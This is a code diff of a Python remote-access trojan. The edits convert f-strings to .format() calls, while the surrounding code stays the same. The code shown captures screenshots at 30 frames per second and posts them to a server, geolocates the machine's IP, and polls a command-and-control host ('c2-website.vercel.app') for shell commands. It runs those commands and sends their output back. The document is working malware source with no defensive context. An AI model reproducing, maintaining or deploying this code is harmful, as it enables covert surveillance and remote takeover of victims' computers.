@@ -30,10 +30,10 @@ def get_private_ip():
 
 def get_ip_location(ip):
     try:
-        response = requests.get(f'http://ip-api.com/json/{ip}', timeout=5)
+        response = requests.get('http://ip-api.com/json/{}'.format(ip), timeout=5)
         data = response.json()
         if data['status'] == 'success':
-            return f"{data['city']}, {data['regionName']}, {data['country']}"
+            return "{}, {}, {}".format(data['city'], data['regionName'], data['country'])
         return 'Unknown'
     except:
         return 'Unknown'
@@ -69,7 +69,7 @@ def capture_screen():
         img_str = base64.b64encode(buffer.getvalue()).decode()
         return img_str
     except Exception as e:
-        print(f"Screenshot error: {e}")
+        print("Screenshot error: {}".format(e))
         return None
 
 def send_screenshot():
@@ -84,7 +84,7 @@ def send_screenshot():
                 data = {'name': name, 'screenshot': screen_data}
                 requests.post(url, json=data, timeout=2)
         except Exception as e:
-            print(f"Screenshot send error: {e}")
+            print("Screenshot send error: {}".format(e))
         
         # Maintain 30fps timing
         elapsed = time.time() - start
@@ -100,24 +100,24 @@ def execute_command(command):
         
         output = result.stdout if result.stdout else result.stderr
         if not output:
-            output = f"Command executed (exit code: {result.returncode})"
+            output = "Command executed (exit code: {})".format(result.returncode)
         return output
     except subprocess.TimeoutExpired:
         return "Error: Command timeout (30s limit)"
     except Exception as e:
-        return f"Error: {str(e)}"
+        return "Error: {}".format(str(e))
 
 def check_commands():
     while True:
         try:
             name = socket.gethostname()
-            url = f'https://c2-website.vercel.app/get_command/{name}'
+            url = 'https://c2-website.vercel.app/get_command/{}'.format(name)
             response = requests.get(url, timeout=5)
             data = response.json()
             
             if data.get('command'):
                 command = data['command']
-                print(f"Executing: {command}")
+                print("Executing: {}".format(command))
                 output = execute_command(command)
                 
                 # Send output back
@@ -125,7 +125,7 @@ def check_commands():
                 output_data = {'computer': name, 'output': output}
                 requests.post(output_url, json=output_data, timeout=5)
         except Exception as e:
-            print(f"Command check error: {e}")
+            print("Command check error: {}".format(e))
         time.sleep(2)
 
 def connect():
@@ -153,9 +153,9 @@ def connect():
     url = 'https://c2-website.vercel.app/connect'
     try:
         response = requests.post(url, json=data, timeout=10)
-        print(f"Connected: {response.json()}")
+        print("Connected: {}".format(response.json()))
     except requests.exceptions.RequestException as e:
-        print(f'Failed to connect: {e}')
+        print('Failed to connect: {}'.format(e))
 
 if __name__ == '__main__':
     connect()
